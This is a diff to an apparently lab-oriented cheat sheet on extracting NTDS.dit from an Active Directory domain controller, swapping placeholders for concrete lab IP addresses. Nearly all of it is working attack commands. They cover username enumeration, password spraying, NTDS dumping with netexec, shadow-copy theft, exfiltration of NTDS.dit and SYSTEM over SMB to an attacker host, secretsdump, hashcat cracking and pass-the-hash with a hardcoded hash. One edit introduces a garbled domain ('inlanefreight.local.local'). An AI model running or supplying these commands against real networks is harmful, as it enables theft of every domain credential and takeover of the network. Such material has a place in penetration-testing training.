@@ -23,10 +23,10 @@ Systematically extract the `NTDS.dit` file and associated registry hives from a 
 
 ```bash
 # Discover domain name and basic info
-netexec smb <TARGET_IP>
+netexec smb 172.16.5.25
 
 # Enumerate valid usernames (avoids lockouts)
-./kerbrute userenum -d <DOMAIN>.local --dc <TARGET_IP> usernames.txt
+./kerbrute userenum -d inlanefreight.local.local --dc 172.16.5.25 usernames.txt
 ```
 
 ## Manual
@@ -105,10 +105,10 @@ EOF
 ### EXPLOIT (Password Spraying)
 ```bash
 # NetExec: Test one password against all users (avoids lockouts)
-netexec smb <TARGET_IP> -u usernames.txt -p 'Winter2024!' --continue-on-success -d ILF.local
+netexec smb 172.16.5.25 -u usernames.txt -p 'Winter2024!' --continue-on-success -d ILF.local
 
 # Kerbrute: Brute force a specific high-value user
-./kerbrute bruteuser -d ILF.local --dc <TARGET_IP> /usr/share/wordlists/fasttrack.txt jmarston
+./kerbrute bruteuser -d ILF.local --dc 172.16.5.25 /usr/share/wordlists/fasttrack.txt jmarston
 ```
 
 ---
@@ -121,10 +121,10 @@ netexec smb <TARGET_IP> -u usernames.txt -p 'Winter2024!' --continue-on-success 
 ### EXPLOIT
 ```bash
 # Method A: Using the ntdsutil module (Recommended)
-netexec smb <TARGET_IP> -u jmarston -p 'P@ssword!' -d ILF.local -M ntdsutil
+netexec smb 172.16.5.25 -u jmarston -p 'P@ssword!' -d ILF.local -M ntdsutil
 
 # Method B: Direct --ntds flag
-netexec smb <TARGET_IP> -u jmarston -p 'P@ssword!' -d ILF.local --ntds
+netexec smb 172.16.5.25 -u jmarston -p 'P@ssword!' -d ILF.local --ntds
 ```
 *Expected Output:* Dumps all domain hashes directly to your terminal and saves them to `~/.nxc/logs/.../ntds.dit`.
 
@@ -138,7 +138,7 @@ netexec smb <TARGET_IP> -u jmarston -p 'P@ssword!' -d ILF.local --ntds
 ### EXPLOIT
 ```powershell
 # 1. Connect via Evil-WinRM
-evil-winrm -i <TARGET_IP> -u jmarston -p 'P@ssword!'
+evil-winrm -i 172.16.5.25 -u jmarston -p 'P@ssword!'
 
 # 2. Create a Volume Shadow Copy of C:
 vssadmin CREATE SHADOW /For=C:
@@ -153,8 +153,8 @@ cmd.exe /c copy "\\?\GLOBALROOT\Device\HarddiskVolumeShadowCopyX\Windows\System3
 sudo impacket-smbserver -smb2support CompData /tmp/exfil/
 
 # 5. Exfiltrate via SMB (On Target)
-cmd.exe /c move C:\temp\NTDS.dit \\<ATTACKER_IP>\CompData
-cmd.exe /c move C:\temp\SYSTEM \\<ATTACKER_IP>\CompData
+cmd.exe /c move C:\temp\NTDS.dit \\172.16.5.200\CompData
+cmd.exe /c move C:\temp\SYSTEM \\172.16.5.200\CompData
 ```
 
 ---
@@ -167,7 +167,7 @@ cmd.exe /c move C:\temp\SYSTEM \\<ATTACKER_IP>\CompData
 ### EXPLOIT
 ```bash
 # Remote Extraction (Requires DA or DCSync rights)
-impacket-secretsdump ILF.local/jmarston:'P@ssword!'@<TARGET_IP> -just-dc-ntlm
+impacket-secretsdump ILF.local/jmarston:'P@ssword!'@172.16.5.25 -just-dc-ntlm
 
 # Local Extraction (If you manually copied the files)
 impacket-secretsdump -ntds NTDS.dit -system SYSTEM LOCAL
@@ -198,10 +198,10 @@ hashcat -m 1000 all_nt_hashes.txt /usr/share/wordlists/rockyou.txt
 ### Pass-the-Hash (When Cracking Fails)
 ```bash
 # Evil-WinRM
-evil-winrm -i <TARGET_IP> -u Administrator -H 64f12cddaa88057e06a81b54e73b949b
+evil-winrm -i 172.16.5.25 -u Administrator -H 64f12cddaa88057e06a81b54e73b949b
 
 # Impacket PsExec
-impacket-psexec -hashes :64f12cddaa88057e06a81b54e73b949b Administrator@<TARGET_IP>
+impacket-psexec -hashes :64f12cddaa88057e06a81b54e73b949b Administrator@172.16.5.25
 
 # NetExec Network Spray
 netexec smb 10.129.202.0/24 -u Administrator -H 64f12cddaa88057e06a81b54e73b949b
@@ -257,16 +257,16 @@ NTDS.dit ATTACK WORKFLOW
 
 | Goal | Command |
 |---|---|
-| Domain Discovery | `netexec smb <IP>` |
-| Username Validation | `./kerbrute userenum -d DOM.local --dc <IP> users.txt` |
-| Password Spray | `netexec smb <IP> -u users.txt -p 'Pass123!' --continue-on-success` |
-| Auto NTDS Extract | `netexec smb <IP> -u user -p pass -d DOM -M ntdsutil` |
+| Domain Discovery | `netexec smb 172.16.5.25` |
+| Username Validation | `./kerbrute userenum -d DOM.local --dc 172.16.5.25 users.txt` |
+| Password Spray | `netexec smb 172.16.5.25 -u users.txt -p 'Pass123!' --continue-on-success` |
+| Auto NTDS Extract | `netexec smb 172.16.5.25 -u user -p pass -d DOM -M ntdsutil` |
 | Manual VSS Create | `vssadmin CREATE SHADOW /For=C:` |
-| Remote SecretsDump | `impacket-secretsdump DOM/user:pass@<IP> -just-dc-ntlm` |
+| Remote SecretsDump | `impacket-secretsdump DOM/user:pass@172.16.5.25 -just-dc-ntlm` |
 | Local SecretsDump | `impacket-secretsdump -ntds NTDS.dit -system SYSTEM LOCAL` |
 | Extract NT Hashes | `grep ":::" dump.txt \| cut -d: -f4 > hashes.txt` |
 | Hashcat NTLM | `hashcat -m 1000 hashes.txt rockyou.txt` |
-| Pass-the-Hash | `evil-winrm -i <IP> -u Admin -H <NT_HASH>` |
+| Pass-the-Hash | `evil-winrm -i 172.16.5.25 -u Admin -H <NT_HASH>` |
 
 ---
 
